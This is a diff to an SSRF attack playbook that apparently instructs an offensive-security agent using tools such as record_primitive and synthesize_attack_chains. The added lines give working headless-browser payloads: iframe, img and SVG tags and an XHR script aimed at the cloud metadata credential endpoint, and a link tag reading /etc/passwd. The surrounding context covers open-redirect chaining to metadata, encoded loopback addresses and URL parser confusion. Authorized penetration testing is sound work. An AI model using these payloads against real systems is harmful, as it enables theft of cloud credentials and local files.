@@ -46,7 +46,8 @@ IPs, or file locations:
   `/documents/fetch?link=`).
 - **Preview & Proxy Services**: Link unfurling, Open Graph cards (`/preview?target=`,
   `/proxy?url=`, `/oembed?url=`).
-- **Document & PDF Renderers**: HTML-to-PDF utilities (`/export/pdf?url=`, `/print?page=`).
+- **Document & PDF Renderers**: HTML-to-PDF utilities (`/export/pdf?url=`, `/print?page=`, `/render/invoice`).
+- **Headless Browser & Screenshot Engines**: Puppeteer, Playwright, Chromium DevTools, wkhtmltopdf, WeasyPrint, PrinceXML capturing webpage previews or rendering reports.
 - **OAuth & SSO Providers**: Dynamic issuer discovery (`/.well-known/openid-configuration`,
   `jwks_uri`, `redirect_uri`).
 
@@ -139,7 +140,7 @@ When the application implements URL filters or IP allowlists:
 If the application only allows fetching URLs matching `https://example.com/*`:
 1. Find an Open Redirect on `https://example.com/oauth/callback?next=...` or
    `https://example.com/redirect?url=...`.
-2. Record `record_primitive(type="open_redirect", value="...")`.
+2. Record `record_primitive(primitive_type="open_redirect", value=redirect_url, source_surface=redirect_endpoint, description="Open redirect on allowlisted domain")`.
 3. Synthesize the attack chain via `synthesize_attack_chains`.
 4. Supply `https://example.com/redirect?url=http://169.254.169.254/latest/meta-data/`.
    Many backend HTTP libraries follow 301/302 redirects automatically without re-validating the
@@ -154,7 +155,26 @@ URL parsers often fail to recognize alternative numerical representations of loo
 - **Octal Notation**: `http://017700000001/` or `http://0177.0.0.1/` or `http://025177524776/`
 - **IPv6 Loopback**: `http://[::1]/` or `http://[::ffff:127.0.0.1]/` or `http://[0:0:0:0:0:ffff:127.0.0.1]/`
 
-### Technique 3: URL Parser Confusion & Delimiters
+### Technique 3: Headless Browser & Document Rendering SSRF
+When an application converts user-supplied HTML or Markdown into PDF/images (using Puppeteer, Chromium, wkhtmltopdf, WeasyPrint):
+1. **HTML Element Injection**:
+   - `iframe` injection: `<iframe src="http://169.254.169.254/latest/meta-data/"></iframe>`
+   - `link` attachment: `<link rel="attachment" href="file:///etc/passwd">`
+   - Image rendering: `<img src="http://169.254.169.254/latest/meta-data/">`
+   - SVG XML entities: `<svg><image href="http://169.254.169.254/latest/meta-data/iam/security-credentials/"/></svg>`
+2. **JavaScript Execution in Render Context**:
+   If the headless browser executes client-side JavaScript before printing:
+   ```html
+   <script>
+     var xhr = new XMLHttpRequest();
+     xhr.open('GET', 'http://169.254.169.254/latest/meta-data/iam/security-credentials/', false);
+     xhr.send();
+     document.write('<pre>' + xhr.responseText + '</pre>');
+   </script>
+   ```
+   Inspect the resulting rendered PDF for reflected AWS/GCP metadata credentials or local file contents.
+
+### Technique 4: URL Parser Confusion & Delimiters
 Differentials between the validation library and the backend HTTP client:
 - **Userinfo Trick**: `http://whitelisted.com@127.0.0.1/` or `http://expected-host.com:password@127.0.0.1/`. The parser considers `whitelisted.com` the host, while the HTTP fetcher connects to `127.0.0.1`.
 - **Hash / Fragment Truncation**: `http://127.0.0.1#whitelisted.com` or `http://127.0.0.1?@whitelisted.com`.
